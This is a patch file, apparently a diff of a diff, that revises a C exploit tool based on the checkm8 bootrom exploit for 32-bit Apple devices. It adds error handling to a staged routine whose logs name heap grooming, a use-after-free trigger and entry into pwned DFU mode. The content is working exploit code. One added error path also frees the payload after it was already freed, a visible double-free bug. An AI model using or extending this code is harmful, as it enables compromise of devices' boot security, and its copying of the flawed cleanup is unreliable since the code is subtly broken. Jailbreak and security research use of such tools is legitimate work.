@@ -1,5 +1,5 @@
 diff --git a/exploit.c b/exploit.c
-index bde417f..0397f0d 100755
+index bde417f..b269a55 100755
 --- a/exploit.c
 +++ b/exploit.c
 @@ -3,11 +3,17 @@
@@ -20,7 +20,7 @@ index bde417f..0397f0d 100755
  #ifdef DEBUG
  #define debug(x, args...) printf("[DEBUG] "x"\n", ##args)
  #else
-@@ -210,7 +216,236 @@ int get_exploit_configuration(uint16_t cpid, uint16_t* large_leak, uint16_t* hol
+@@ -210,7 +216,246 @@ int get_exploit_configuration(uint16_t cpid, uint16_t* large_leak, uint16_t* hol
      }
  }
  
@@ -173,7 +173,12 @@ index bde417f..0397f0d 100755
 +    usb_log_ts("Heap grooming complete.");
 +
 +    usb_log_ts("Stage 2/6: USB reset and clean re-acquire...");
-+    usb_reset(device);
++    int reset_ret = usb_reset(device);
++    if(reset_ret != 0 && reset_ret != LIBUSB_ERROR_NOT_FOUND) {
++        usb_log_ts("ERROR: grooming reset failed; aborting before UaF trigger.");
++        free(payload);
++        return NULL;
++    }
 +    device = reacquire_dfu_clean_8947(device, 6.0, 1);
 +    if(!device) { usb_log_ts("ERROR: device did not reappear after groom reset."); free(payload); return NULL; }
 +
@@ -215,7 +220,12 @@ index bde417f..0397f0d 100755
 +    free(payload);
 +
 +    usb_log_ts("Stage 5/6: Final USB reset and reopening DFU handle...");
-+    usb_reset(device);
++    reset_ret = usb_reset(device);
++    if(reset_ret != 0 && reset_ret != LIBUSB_ERROR_NOT_FOUND) {
++        usb_log_ts("ERROR: final reset failed; cannot verify PWND with an invalid handle.");
++        free(payload);
++        return NULL;
++    }
 +    device = reacquire_dfu_clean_8947(device, 8.0, 1);
 +    if(!device) {
 +        log_ts("Retrying USB scan after final reset...");
@@ -257,7 +267,7 @@ index bde417f..0397f0d 100755
      LOG("*** based on checkm8 exploit by axi0mX\n");
      LOG("**  pwned dfu for 32-bit devices based on belladonna by synackuk\n");
      LOG("**  improved by dora2_yururi\n");
-@@ -409,24 +644,65 @@ usb_device_t checkm8_exploit(usb_device_t device) {
+@@ -409,24 +654,65 @@ usb_device_t checkm8_exploit(usb_device_t device) {
      default_prog_cb(prog); // 98%
  
  #ifndef __APPLE__
@@ -328,7 +338,7 @@ index bde417f..0397f0d 100755
      
      default_prog_cb(prog); // 100%
      debug("device is now in pwned DFU mode");
-@@ -1072,6 +1348,8 @@ void usage(char** argv) {
+@@ -1072,6 +1358,8 @@ void usage(char** argv) {
  }
  
  int main(int argc, char** argv) {
